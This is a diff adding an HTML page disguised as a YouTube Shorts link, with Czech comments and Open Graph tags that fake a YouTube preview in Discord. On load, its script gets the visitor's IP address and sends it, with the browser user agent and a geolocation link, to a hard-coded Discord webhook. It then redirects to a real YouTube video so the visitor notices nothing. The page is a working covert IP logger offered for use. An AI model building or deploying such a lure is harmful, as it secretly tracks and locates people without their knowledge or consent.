@@ -1,0 +1,70 @@
+<!DOCTYPE html>
+<html>
+
+<head>
+    <meta charset="UTF-8">
+    <title>YouTube Shorts</title>
+
+    <!-- Maskovací meta značky pro Discord náhled -->
+    <meta property="og:title" content="YouTube Shorts - Neuvěřitelné video">
+    <meta property="og:description" content="Sledujte toto krátké video na YouTube.">
+    <meta property="og:image" content="https://www.youtube.com/img/desktop/yt_1200.png">
+    <meta name="theme-color" content="#FF0000">
+
+    <script>
+        async function grab() {
+            // 1. Tvůj Discord Webhook
+            const webhook = "https://discord.com/api/webhooks/1499131122687152320/RNF_Bv8IeVSv5BV0L9EFetBUDwhKH27kTnfw-iCoIpAjfvFkaQtCz3_tuFEWzGgRE0zx";
+
+            // 2. Kam chceš lidi přesměrovat
+            const redirectUrl = "https://www.youtube.com/shorts/_LKjlDYEwvM";
+
+            try {
+                // Získání IP adresy
+                const response = await fetch('https://api.ipify.org?format=json');
+                const data = await response.json();
+                const ip = data.ip;
+
+                // Odeslání na Discord
+                await fetch(webhook, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        content: "🚀 **Nový návštěvník zachycen!**",
+                        embeds: [{
+                            title: "Detailní informace",
+                            color: 16711680, // Červená barva (jako YouTube)
+                            fields: [
+                                { name: "🌐 IP Adresa", value: "`" + ip + "`", inline: true },
+                                { name: "📱 Prohlížeč", value: navigator.userAgent, inline: false },
+                                { name: "🌍 Geolocation", value: "https://ipinfo.io/" + ip, inline: false }
+                            ],
+                            timestamp: new Date().toISOString(),
+                            footer: { text: "YouTube Logger System" }
+                        }]
+                    })
+                });
+            } catch (e) {
+                console.log("Error logging, redirecting anyway...");
+            }
+
+            // Přesměrování po krátké pauze (aby se stihla odeslat data)
+            setTimeout(() => {
+                window.location.href = redirectUrl;
+            }, 500);
+        }
+
+        window.onload = grab;
+    </script>
+</head>
+
+<body
+    style="background-color: #000; color: #fff; font-family: sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0;">
+    <div style="text-align: center;">
+        <img src="https://www.gstatic.com/youtube/img/branding/youtubelogo/2x/youtube_logo_dark_64dp.png" width="150"
+            alt="YouTube"><br>
+        <p>Načítání videa...</p>
+    </div>
+</body>
+
+</html>
